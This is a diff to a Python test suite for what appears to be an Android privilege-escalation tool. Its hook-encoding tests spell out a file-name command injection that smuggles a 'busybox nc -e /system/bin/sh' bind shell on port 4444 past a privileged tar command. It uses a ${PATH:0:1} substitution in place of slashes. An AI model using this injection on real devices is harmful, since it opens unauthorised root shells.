@@ -49,14 +49,20 @@ class FakeSocket:
 
 
 class HookEncoding(unittest.TestCase):
-    def test_listener_hook_name_has_no_separator(self):
+    def test_listener_hook_name_fits_monitor_command_buffer(self):
         name = spt.hook_name(1, spt.LISTENER_COMMAND)
-        self.assertTrue(name.startswith("ktop.log.9999901;x=${PATH:0:1};("))
+        self.assertTrue(name.startswith("ktop.log.9999901;x=${PATH:0:1};"))
         self.assertNotIn("/", name)
         self.assertNotIn(".tar.gz", name)
-        self.assertLessEqual(len(name.encode()), spt.NAME_MAX)
-        self.assertIn("(busybox nc -ll -p 4444 -e ${x}system${x}bin${x}sh &)",
-                      name)
+        self.assertEqual(spt.HOOK_NAME_MAX, 85)
+        self.assertLessEqual(len(name.encode()), spt.HOOK_NAME_MAX)
+        self.assertIn("busybox nc -ll -p 4444 -e ${x}system${x}bin${x}sh &", name)
+        # Exact formatted tar command length must stay within the 255-byte buffer.
+        directory = f"{spt.HOOK_BASE}/0"
+        command_len = len(
+            f"busybox tar -zvcf {directory}/{name}.tar.gz -C {directory} {name}"
+        )
+        self.assertLessEqual(command_len, spt.MONITOR_COMMAND_BYTES)
 
     def test_all_indices_and_paths(self):
         paths = spt.hook_paths(spt.LISTENER_COMMAND)
@@ -77,6 +83,13 @@ class HookEncoding(unittest.TestCase):
             spt.hook_name(5, "id")
         with self.assertRaises(ValueError):
             spt.hook_name(1, "x" * 300)
+        # The formatted monitor command, not the ext4 name limit, is decisive.
+        current = len(spt.hook_name(1, spt.LISTENER_COMMAND).encode())
+        room = spt.HOOK_NAME_MAX - current
+        self.assertGreaterEqual(room, 0)
+        spt.hook_name(1, spt.LISTENER_COMMAND + "x" * room)
+        with self.assertRaises(ValueError):
+            spt.hook_name(1, spt.LISTENER_COMMAND + "x" * (room + 1))
 
     def test_reject_control_characters_and_empty(self):
         for command in ("", "a\nb", "a\rb", "a\tb", "a\0b"):
@@ -146,6 +159,11 @@ class ShellHelpers(unittest.TestCase):
         self.assertEqual(port, 41234)
         adb.assert_called_once_with("forward", "tcp:0", "tcp:4444",
                                     serial="SER", check=False)
+        # benign adb daemon warnings on stderr must not leak the created forward
+        with mock.patch.object(
+                spt.vp, "adb",
+                return_value=result("41235\n", stderr="* daemon started\n")):
+            self.assertEqual(spt.adb_forward_start("SER"), 41235)
 
     def test_adb_forward_start_rejects_bad_output(self):
         for r in (result(returncode=1, stderr="cannot bind\n"),
@@ -225,17 +243,20 @@ class StartShell(unittest.TestCase):
         clean.assert_called_once_with("SER", command=spt.LISTENER_COMMAND)
         fwd_rm.assert_not_called()
 
-    def test_timeout_cleans_hooks_and_forward(self):
+    def test_timeout_cleans_hooks_and_forward_and_warns_about_listener(self):
         with mock.patch.object(spt, "check_root"), \
                 mock.patch.object(spt, "adb_forward_start", return_value=41234), \
                 mock.patch.object(spt, "arm_hooks"), \
                 mock.patch.object(spt, "probe_services_shell", return_value=False), \
                 mock.patch.object(spt, "cleanup_hooks") as clean, \
                 mock.patch.object(spt, "adb_forward_remove") as fwd_rm, \
-                mock.patch.object(spt.time, "monotonic", side_effect=[0.0, 10.0]):
+                mock.patch.object(spt.time, "monotonic", side_effect=[0.0, 10.0]), \
+                contextlib.redirect_stderr(io.StringIO()) as err:
             with self.assertRaises(SystemExit) as cm:
                 spt.start_sys_perf_shell("SER", timeout=10, poll_interval=1)
         self.assertIn("timed out", str(cm.exception))
+        self.assertIn("TCP 4444", str(cm.exception))
+        self.assertIn("WARNING", err.getvalue())
         clean.assert_called_once_with("SER", command=spt.LISTENER_COMMAND)
         fwd_rm.assert_called_once_with(41234, serial="SER")
 
@@ -277,19 +298,54 @@ class StartShell(unittest.TestCase):
         probe.assert_called_once_with("192.168.60.2", 4444)
         fwd_rm.assert_not_called()
 
-    def test_cleanup_failure_after_ready_is_fatal_and_removes_forward(self):
+    def test_cleanup_failure_after_ready_stops_listener_and_removes_forward(self):
         with mock.patch.object(spt, "check_root"), \
                 mock.patch.object(spt, "adb_forward_start", return_value=41234), \
                 mock.patch.object(spt, "arm_hooks"), \
                 mock.patch.object(spt, "probe_services_shell", return_value=True), \
                 mock.patch.object(spt, "cleanup_hooks",
                                   side_effect=SystemExit("cleanup failed")) as clean, \
+                mock.patch.object(spt, "stop_remote_listener",
+                                  return_value=True) as stop_listener, \
                 mock.patch.object(spt, "adb_forward_remove") as fwd_rm:
             with self.assertRaises(SystemExit) as cm:
                 spt.start_sys_perf_shell("SER")
         self.assertIn("hooks may remain", str(cm.exception))
+        self.assertIn("attempted to stop", str(cm.exception))
         self.assertGreaterEqual(clean.call_count, 1)
+        stop_listener.assert_called_once_with("127.0.0.1", 41234)
         fwd_rm.assert_called_once_with(41234, serial="SER")
+
+    def test_cleanup_failure_warns_if_listener_stop_cannot_confirm(self):
+        with mock.patch.object(spt, "check_root"), \
+                mock.patch.object(spt, "adb_forward_start", return_value=41234), \
+                mock.patch.object(spt, "arm_hooks"), \
+                mock.patch.object(spt, "probe_services_shell", return_value=True), \
+                mock.patch.object(spt, "cleanup_hooks",
+                                  side_effect=SystemExit("cleanup failed")), \
+                mock.patch.object(spt, "stop_remote_listener", return_value=False), \
+                mock.patch.object(spt, "adb_forward_remove"):
+            with self.assertRaises(SystemExit) as cm:
+                spt.start_sys_perf_shell("SER")
+        self.assertIn("may still be running", str(cm.exception))
+
+    def test_custom_port_requires_matching_listener_command(self):
+        with self.assertRaises(ValueError):
+            spt.start_sys_perf_shell("SER", port=5555)
+        with self.assertRaises(ValueError):
+            spt.start_sys_perf_shell("SER", port=0)
+
+    def test_stop_remote_listener_sends_pkill_and_reports_failure(self):
+        sock = FakeSocket(steps=[b""])
+        with mock.patch.object(spt.socket, "create_connection", return_value=sock):
+            self.assertTrue(spt.stop_remote_listener("127.0.0.1", 41234))
+        self.assertIn(b"pkill -9 -f 'nc -ll -p 4444'", sock.sent[0])
+        sock = FakeSocket(steps=[b"sh: pkill: not found\n"])
+        with mock.patch.object(spt.socket, "create_connection", return_value=sock):
+            self.assertFalse(spt.stop_remote_listener("127.0.0.1", 41234))
+        with mock.patch.object(spt.socket, "create_connection",
+                               side_effect=ConnectionRefusedError("closed")):
+            self.assertFalse(spt.stop_remote_listener("127.0.0.1", 41234))
 
     def test_cleanup_sys_perf_shell_warns_if_remove_fails(self):
         with mock.patch.object(spt, "adb_forward_remove", return_value=False), \
